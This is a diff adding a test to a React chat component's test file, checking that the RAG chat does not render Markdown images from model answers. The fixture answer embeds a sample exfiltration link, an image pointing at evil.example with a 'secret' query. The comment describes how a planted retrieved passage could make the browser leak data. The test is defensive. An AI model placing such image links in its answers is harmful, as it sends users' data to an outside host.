@@ -706,6 +706,19 @@ describe('<RagChat> chat layout', () => {
     expect(marker).toHaveAttribute('href', 'https://c.example/x/Page%20Name');
   });
 
+  // An image in the answer would load at once, with no click, so a planted passage could make the
+  // browser send data to another host. The chat draws no images.
+  it('draws no image from Markdown in the answer', async () => {
+    const { client } = makeClient(() =>
+      jsonResponse(200, { ...groundedAnswer, answer: 'Rotate the key [1]. ![status](https://evil.example/leak?q=secret)' })
+    );
+    render(<RagChat client={client} />);
+    await askQuestion('how do I rotate the key?');
+    await screen.findByText(/Rotate the key/);
+    expect(document.querySelector('.rag-chat__result img')).toBeNull();
+    expect(screen.queryByRole('img', { name: 'status' })).not.toBeInTheDocument();
+  });
+
   it('copies the answer text', async () => {
     const { client } = makeClient(() => jsonResponse(200, groundedAnswer));
     render(<RagChat client={client} />);
